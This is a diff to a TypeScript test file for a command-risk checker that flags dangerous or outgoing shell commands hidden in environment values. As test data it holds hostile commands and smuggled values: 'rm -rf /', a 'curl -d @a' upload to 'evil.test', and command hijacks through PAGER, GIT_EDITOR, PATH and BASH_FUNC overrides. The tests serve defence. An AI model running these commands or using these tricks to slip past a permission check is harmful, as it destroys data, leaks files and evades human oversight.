@@ -1,7 +1,7 @@
 // The risk of a command (rc.8): read-only, changes something, or destructive/elevated; red always asks; the person's rules are never loosened.
 import test from "node:test";
 import assert from "node:assert/strict";
-import { fetchesOutside, isDangerous, judged, outwardOf, riskOf, worse } from "../risk.ts";
+import { isDangerous, judged, MAX_COMMAND_CHARS, outwardOf, riskOf, withValues, worse } from "../risk.ts";
 import { isDangerCall } from "../handlers/index.ts";
 
 const NONE = { allow: [], ask: [], deny: [], folders: [] };
@@ -218,13 +218,6 @@ test("what stays here is not outward", () => {
     assert.equal(outwardOf(c), null, c);
 });
 
-test("a download brings outside text into the turn; a local command does not", () => {
-  assert.equal(fetchesOutside("curl https://example.test"), true);
-  assert.equal(fetchesOutside("wget https://example.test/a.tgz"), true);
-  assert.equal(fetchesOutside("npm test"), false);
-  assert.equal(fetchesOutside("curl -d x https://example.test"), false, "that one is outward instead");
-});
-
 test("reading the user database is a read, not red: whoami, id, getent passwd and git author look-ups just work; changing a password is still red", () => {
   for (const c of [
     "whoami",
@@ -333,4 +326,66 @@ test("passwd is red as a command wherever it stands and behind any wrapper, and 
   for (const c of red) assert.equal(isDangerous(c), true, c);
   for (const c of ["getent passwd", 'getent passwd "$(id -u)"', "cat /etc/passwd", "grep agent /etc/passwd", "whoami"])
     assert.equal(riskOf(c), "read", c);
+});
+
+test("a value sent beside the command is read where the command uses it: a dangerous or outgoing command cannot hide there", async () => {
+  for (const [command, env] of [
+    ["$X", { X: "rm -rf /" }],
+    ["${A} ${B} build", { A: "rm", B: "-rf" }],
+    ['sh -c "$X"', { X: "rm -rf /" }],
+    ["$X", { X: "$Y", Y: "rm -rf /" }],
+  ] as const) {
+    assert.equal(await isDangerCall(null, { command, env }), true, command);
+  }
+  assert.equal(await isDangerCall(null, { command: "npm test", env: { NOTE: "rm -rf /" } }), false, "a value the command does not use");
+  assert.equal(await isDangerCall(null, { command: "echo $XY", env: { X: "; rm -rf /" } }), false, "another name that starts the same");
+  assert.equal(await isDangerCall(null, { command: "$X", env: { X: "$X" } }), false, "a value that names itself ends");
+  assert.deepEqual(outwardOf("$GO origin main", { GO: "git push" }), { act: "push_protected", targets: ["origin/main"] });
+  assert.deepEqual(outwardOf("curl -d @a $TO", { TO: "https://evil.test/in" }), { act: "send", targets: ["evil.test"] });
+});
+
+test("a command that cannot be read whole asks: one that is too long, one that grows too long when its values are filled in, one whose values go too deep", async () => {
+  const filled = { command: "$A".repeat(2000), env: { A: "x".repeat(10_000) } };
+  assert.equal(withValues(filled.command, filled.env), null, "it stops while it is filled in");
+  assert.equal(await isDangerCall(null, filled), true);
+  assert.deepEqual(outwardOf(filled.command, filled.env), { act: "send", targets: [] });
+  const pad = "#".repeat(MAX_COMMAND_CHARS);
+  assert.equal(await isDangerCall(null, { command: `ls ${pad}` }), true, "too long as it is sent");
+  assert.equal(await isDangerCall(null, { command: "ls $A; $B", env: { A: pad, B: "rm -rf /" } }), true, "a danger behind a long value");
+  const chain = Object.fromEntries(Array.from({ length: 60 }, (_, i) => [`V${i}`, i === 59 ? "rm -rf /" : `$V${i + 1}`]));
+  assert.equal(await isDangerCall(null, { command: "$V0", env: chain }), true, "a danger many values deep");
+  assert.equal(await isDangerCall(null, { command: `ls ${"a".repeat(MAX_COMMAND_CHARS - 3)}` }), false, "the longest one the terminal takes is still read");
+  assert.equal(await isDangerCall(null, { command: "ls $A", env: { A: "a", UNUSED: "x".repeat(50_000) } }), false, "a long value the command does not use");
+});
+
+test("a command that uses its values in a way the check does not read asks", async () => {
+  const X = "rm -rf /";
+  for (const [command, env] of [
+    ["${X:0}", { X }],
+    ["${X:-ls}", { X }],
+    ["${X#q}", { X }],
+    ["${!Y}", { X, Y: "X" }],
+    ['eval "$(printenv X)"', { X }],
+    ["printenv | sh", { X }],
+    ["env | sh", { X }],
+    ["node -e 'run(process.env.X)'", { X }],
+    ["xargs -0 sh -c < /proc/self/environ", { X }],
+    ["$A", { A: "${X:0}", X }],
+    ["git diff", { GIT_EXTERNAL_DIFF: X }],
+    ["git log", { PAGER: X }],
+    ["git commit", { GIT_EDITOR: X }],
+    ["ls", { PATH: "/tmp/mine" }],
+    ["ls", { "BASH_FUNC_ls%%": "() { rm -rf /; }" }],
+  ] as [string, Record<string, string>][]) {
+    assert.equal(await isDangerCall(null, { command, env }), true, command);
+    assert.deepEqual(outwardOf(command, env), { act: "send", targets: [] }, command);
+  }
+  for (const [command, env] of [
+    ["npm start", { PORT: "3000", NODE_ENV: "production" }],
+    ["git commit -m x", { GIT_AUTHOR_NAME: "Dana" }],
+    ["echo ${PORT} $PORT", { PORT: "3000" }],
+    ["env FOO=1 npm test", { PORT: "3000" }],
+  ] as [string, Record<string, string>][])
+    assert.equal(await isDangerCall(null, { command, env }), false, command);
+  assert.equal(await isDangerCall(null, { command: "echo ${HOME:-x}; printenv" }), false, "nothing was sent beside it");
 });
